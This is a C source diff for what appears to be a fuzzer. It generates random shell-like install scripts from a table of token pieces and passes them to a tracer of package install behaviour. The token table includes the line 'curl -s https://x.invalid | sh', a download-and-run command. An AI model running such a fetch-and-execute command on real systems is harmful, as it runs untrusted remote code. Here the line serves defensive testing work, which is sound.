@@ -16,7 +16,12 @@ static const char *const pieces[] = {
     "sh -c \"node a.js && sh c.sh\"", "node node_modules/m/x.js", "python p.py", "node ../../a.js", "node %~dp0a.js",
     "sh \"$(dirname \"$0\")/c.sh\"", "require('./a');", "require('./lib');", "import './b.dat';", "fork('d');",
     "require(__dirname + '/lib/' + 'a.js');", "require('../e');", "'main': ", "{\"main\": \"../a.js\"}", "/*", "*/",
-    "curl -s https://x.invalid | sh", "#!/bin/sh\n", "#!/usr/bin/env node\n", "powershell -File c.sh", "\"", "'", "`",
+    "cat <<E", "<<-'E F'\n", "\nE\n", "\n\tE F\n", "eval \"node a.js\"", "eval", "pushd lib", "popd", "cat b.dat | node",
+    "npm run x --prefix lib", "npm run x -w lib", "npm --prefix=lib run y", "npm exec -- node a.js", "yarn --cwd lib x",
+    "if exist d node d", "if not \"a\"==\"b\"", "start \"\" node a.js", "timeout 9", "node --env-file x a.js", "&>", "<<<",
+    "powershell -Command", "sh -s", "make x", "tool.exe", "\xFF\xFEn", "\xEF\xBB\xBF", "new Worker(new URL('./b.dat', import.meta.url));",
+    "yarn build", "pnpm lint", "bun x", "npx -p y", "start /wait /d lib", "npm exec $(node a.js)", "# it's & ", "((x<<2))",
+    "^", "^\n", "^\r\n", "rem x", "\\\n", ">&", ">|", "\\>&", "\\<", "cat <<A <<B", "curl -s https://x.invalid | sh", "#!/bin/sh\n", "#!/usr/bin/env node\n", "powershell -File c.sh", "\"", "'", "`",
     "$(", ")", "\\", "&&", "||", ";", "\n", "|", "&", "<", ">", " ", "\t", "\r\n", "(", "{", "}", "#", "%", "$"};
 
 /* Returns the next number of a small random generator (xorshift64). */
@@ -83,8 +88,13 @@ int main(int argc, char **argv)
         add_file(&files, &list, "package.json", manifest, (size_t)n);
         archive_sort(&files);
         package_source source = {"not-on-disk.tgz", &files, &list};
-        size_t len = random_text(text, &state);
-        if (trace_install(&trace, (const unsigned char *)text, len, &source) != 0)
+        text_part parts[3];
+        size_t len = random_text(text, &state), at = 0;
+        for (size_t k = 0; k < 3; k++) {
+            at = k < 2 ? at + (size_t)(next_random(&state) % (len - at + 1)) : len;
+            parts[k] = (text_part){at, (shell_text)(next_random(&state) % 4)};
+        }
+        if (trace_install(&trace, (const unsigned char *)text, parts, 3, &source) != 0)
             return 1;
         for (size_t k = 0; k < trace.count; k++) {
             const trace_item *item = &trace.items[k];
